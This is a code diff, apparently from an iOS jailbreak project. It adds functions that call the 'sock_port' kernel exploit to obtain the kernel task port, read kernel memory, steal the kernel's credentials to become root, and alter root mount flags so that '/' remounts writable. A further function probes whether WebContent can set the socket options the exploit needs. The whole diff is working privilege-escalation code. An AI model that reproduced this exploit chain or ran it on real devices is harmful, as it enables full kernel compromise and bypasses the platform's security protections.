@@ -10,10 +10,15 @@
 #import <string.h>
 #import <stdlib.h>
 #import <CommonCrypto/CommonDigest.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
 #import "v0rtex.h"
 #import "offsets.h"
 
 extern char **environ;
+extern mach_port_t sock_port_get_tfp0(kptr_t *);
+extern void init_kernel_memory(mach_port_t);
+extern int disconnectx(int, uint32_t, uint32_t);
 extern kptr_t v0rtex_kcall(kptr_t,kptr_t,kptr_t,kptr_t,kptr_t,kptr_t,kptr_t,kptr_t);
 extern int g_untar_errors;
 extern kptr_t g_v0_self_proc;
@@ -515,6 +520,132 @@ static kern_return_t v0_cb(task_t tfp0, kptr_t kbase, void *data)
           access("/usr/bin/apt-get", X_OK),
           access("/Applications/Breakfast.app/Breakfast", X_OK));
     return st == 0 ? KERN_SUCCESS : KERN_FAILURE;
+}
+
+/* sock_port exploit entry (test): expect tfp0 + kbase, then a kernel read */
+__attribute__((visibility("default")))
+int tessera_sockport(void)
+{
+    kptr_t kb = 0;
+    NSLog(@"TESSERA-SOCKPORT start");
+    mach_port_t tp = sock_port_get_tfp0(&kb);
+    NSLog(@"TESSERA-SOCKPORT tfp0=0x%x kbase=0x%x", (unsigned)tp, (unsigned)kb);
+    if (tp == MACH_PORT_NULL) return 0x60;
+    init_kernel_memory(tp);
+    uint32_t magic = 0;
+    mach_vm_size_t got = 0;
+    kern_return_t kr = mach_vm_read_overwrite(tp, (mach_vm_address_t)kb, 4,
+                                              (mach_vm_address_t)&magic, &got);
+    NSLog(@"TESSERA-SOCKPORT kr=%d magic=0x%x got=%u", (int)kr, magic, (unsigned)got);
+    return 0x61;
+}
+
+/* Mount + credentials via sock_port's tfp0 (no v0rtex) */
+extern uintptr_t task_self_addr(void);
+__attribute__((visibility("default")))
+int tessera_spmount(void)
+{
+    kptr_t kb = 0;
+    mach_port_t tp = sock_port_get_tfp0(&kb);
+    NSLog(@"TESSERA-SPMOUNT tfp0=0x%x kbase=0x%x", (unsigned)tp, (unsigned)kb);
+    if (tp == MACH_PORT_NULL) return 0x70;
+    init_kernel_memory(tp);
+
+    /* steal the kernel credentials (root + kernel label) the safe way:
+       walk kernel_task's task list and match our pid.  No UAF state. */
+    uint32_t ktask = 0;
+    kvread32(tp, kva_of(kb, 0x80456030u), &ktask);            /* kernel_task global */
+    uint32_t mytask = 0, myproc = 0, kproc = 0, kcred = 0;
+    uint32_t t = ktask;
+    int mypid = getpid();
+    for (int i = 0; i < 2000 && t; i++) {
+        uint32_t next = 0, bsd = 0, pid = 0;
+        if (kvread32(tp, t + 0x18, &next) != 0) break;       /* task->tasks.next */
+        if (kvread32(tp, t + 0x22c, &bsd) == 0 && bsd &&
+            kvread32(tp, bsd + 0x8, &pid) == 0 && pid == (uint32_t)mypid) {
+            mytask = t; myproc = bsd; break;
+        }
+        t = next;
+        if (t == ktask) break;
+    }
+    if (ktask) kvread32(tp, ktask + 0x22c, &kproc);
+    if (kproc) kvread32(tp, kproc + 0x98, &kcred);
+    NSLog(@"TESSERA-SPMOUNT creds pid=%d task=0x%x proc=0x%x kcred=0x%x uid=%d",
+          mypid, (unsigned)mytask, (unsigned)myproc, (unsigned)kcred, getuid());
+    if (mytask && myproc && kcred) {
+        kvwrite32(tp, myproc + 0x98, kcred);
+        setuid(0);
+        setgid(0);
+        NSLog(@"TESSERA-SPMOUNT after uid=%d euid=%d", getuid(), geteuid());
+    }
+
+    uint32_t rv = 0, vn = 0, mp = 0, mf = 0, mk = 0;
+    kvread32(tp, kva_of(kb, 0x80456138u), &rv);
+    vn = rv;
+    if (vn) kvread32(tp, vn + 0x84, &mp);
+    if (mp) { kvread32(tp, mp + 0x38, &mf); kvread32(tp, mp + 0x3c, &mk); }
+    NSLog(@"TESSERA-SPMOUNT rootvnode=0x%x mp=0x%x mflag=0x%08x mkern=0x%08x",
+          (unsigned)vn, (unsigned)mp, (unsigned)mf, (unsigned)mk);
+
+    /* find mnt_data by scanning for the hfsmount back-pointer */
+    uint32_t mdata = 0;
+    for (uint32_t off = 0x40; off < 0x400 && mp; off += 4) {
+        uint32_t p = 0, back = 0;
+        if (kvread32(tp, mp + off, &p) != 0 || p < 0x80000000u) continue;
+        kvread32(tp, p + 0x30, &back);
+        if (back == mp) { mdata = p; break; }
+    }
+    uint32_t hf = 0, atrb = 0;
+    if (mdata) { kvread32(tp, mdata, &hf); kvread32(tp, mdata + 0xb8, &atrb); }
+    NSLog(@"TESSERA-SPMOUNT hfs=0x%x hfs_flags=0x%08x vcbAtrb=0x%08x",
+          (unsigned)mdata, (unsigned)hf, (unsigned)atrb);
+
+    const char *dev = "/dev/disk0s1s1";
+    uint32_t mk2 = mk;
+    if (mp) {
+        kvwrite32(tp, mp + 0x38, mf & ~0x4000u);              /* hide MNT_ROOTFS */
+        kvwrite32(tp, mp + 0x3c, mk & ~0x08000000u);          /* clear TYPENAME_OVERRIDE */
+    }
+    errno = 0;
+    int r = mount("hfs", "/", 0x10000u, &dev);
+    int e = errno;
+    uint32_t mf2 = 0;
+    if (mp) { kvread32(tp, mp + 0x38, &mf2); kvread32(tp, mp + 0x3c, &mk2); }
+    NSLog(@"TESSERA-SPMOUNT mount=%d errno=%d mflag=0x%08x mkern=0x%08x",
+          r, e, (unsigned)mf2, (unsigned)mk2);
+    if (mdata) { kvread32(tp, mdata, &hf); kvread32(tp, mdata + 0xb8, &atrb); }
+    NSLog(@"TESSERA-SPMOUNT post hfs_flags=0x%08x vcbAtrb=0x%08x", (unsigned)hf, (unsigned)atrb);
+    if (mp) { kvwrite32(tp, mp + 0x38, mf); kvwrite32(tp, mp + 0x3c, mk); }
+    probe_path("sp-write-usr", "/usr/.tessera-w", O_CREAT | O_WRONLY | O_TRUNC, 0644);
+    return 0x71;
+}
+
+/* sock_port feasibility: WebContent must be able to create an AF_INET6
+   socket and set its IPv6 options.  No kernel exploit here. */
+__attribute__((visibility("default")))
+int tessera_socktest(void)
+{
+    errno = 0;
+    int s = socket(AF_INET6, SOCK_STREAM, IPPROTO_TCP);
+    int e1 = errno;
+    NSLog(@"TESSERA-SOCKTEST socket=%d errno=%d", s, e1);
+    if (s < 0) return 0x50;
+    struct so_np_extensions sonpx;
+    sonpx.npx_flags = SONPX_SETOPTSHUT;
+    sonpx.npx_mask = SONPX_SETOPTSHUT;
+    errno = 0;
+    int r2 = setsockopt(s, SOL_SOCKET, SO_NP_EXTENSIONS, &sonpx, sizeof sonpx);
+    int e2 = errno;
+    int minmtu = -1;
+    errno = 0;
+    int r3 = setsockopt(s, IPPROTO_IPV6, 42 /* IPV6_USE_MIN_MTU */, &minmtu, sizeof minmtu);
+    int e3 = errno;
+    errno = 0;
+    int r4 = disconnectx(s, 0, 0);
+    int e4 = errno;
+    NSLog(@"TESSERA-SOCKTEST np=%d/%d mtu=%d/%d disc=%d/%d", r2, e2, r3, e3, r4, e4);
+    close(s);
+    return 0x51;
 }
 
 __attribute__((visibility("default")))
